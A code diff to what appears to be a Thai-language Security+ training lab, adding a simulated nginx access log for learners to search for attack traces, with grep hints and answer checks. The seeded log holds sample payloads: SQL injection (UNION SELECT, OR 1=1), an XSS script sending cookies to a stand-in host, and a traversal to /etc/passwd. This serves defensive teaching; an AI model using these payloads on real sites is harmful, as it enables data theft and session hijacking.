@@ -669,6 +669,14 @@ sudo fail2ban-client status     <span style="color:#5b6b8c"># ใครถูก
       title: 'Security+ Lab 3B — ไล่ร่องรอยการโจมตีระดับแอปพลิเคชัน (Lesson 14)',
       brief: 'WAF แจ้งเตือนว่ามีการยิงคำสั่งแปลก ๆ เข้าเว็บภายใน คุณต้องยืนยันจาก log ของเว็บเซิร์ฟเวอร์ว่าเป็นการโจมตีจริงไหม เป็นชนิดใด และตรวจว่าแอปตั้งค่าไว้ปลอดภัยพอหรือยัง',
       device: 'linux-sec',
+        // โจทย์สี่ข้อแรกให้ไล่หาร่องรอยการโจมตีใน log แต่ log เริ่มต้นมีแต่ request ปกติสองบรรทัด
+        // ผู้เรียน grep เท่าไรก็ไม่เจอ แล้วข้อท้ายกลับให้บล็อก IP ที่ไม่เคยโผล่ที่ไหนเลย
+        // จึงวางของกลางไว้ให้ครบ: SQLi, XSS, directory traversal และ IP ที่ยิงถี่ที่สุด
+        init: {
+          apply: (st, io) => {
+            io.writeFile('/var/log/nginx/access.log', '192.168.10.55 - - [21/Aug/2026:09:20:11 +0700] GET / 200 612\n203.0.113.66 - - [21/Aug/2026:09:22:04 +0700] GET /product?id=1%27 UNION SELECT username,password FROM users-- 500 0\n203.0.113.66 - - [21/Aug/2026:09:22:19 +0700] GET /search?q=<script>document.location=http://203.0.113.66/c?+document.cookie</script> 200 318\n192.168.10.60 - - [21/Aug/2026:09:22:33 +0700] GET /api 404 153\n203.0.113.66 - - [21/Aug/2026:09:23:02 +0700] GET /download?file=../../../../etc/passwd 403 0\n203.0.113.66 - - [21/Aug/2026:09:23:41 +0700] GET /product?id=1 OR 1=1 200 612\n198.51.100.23 - - [21/Aug/2026:09:24:10 +0700] POST /login 401 0\n');
+          },
+        },
       tasks: [
         { t: 'ค้นหาร่องรอย SQL Injection ใน log ของเว็บ', hint: 'grep -i "union select" /var/log/nginx/access.log', check: (s, h) => said(h, /grep.*union\s+select|grep.*union/i) },
         { t: 'ค้นหาร่องรอย XSS ที่ถูกยิงเข้ามา', hint: 'grep -i "<script" /var/log/nginx/access.log', check: (s, h) => said(h, /grep.*script/i) },
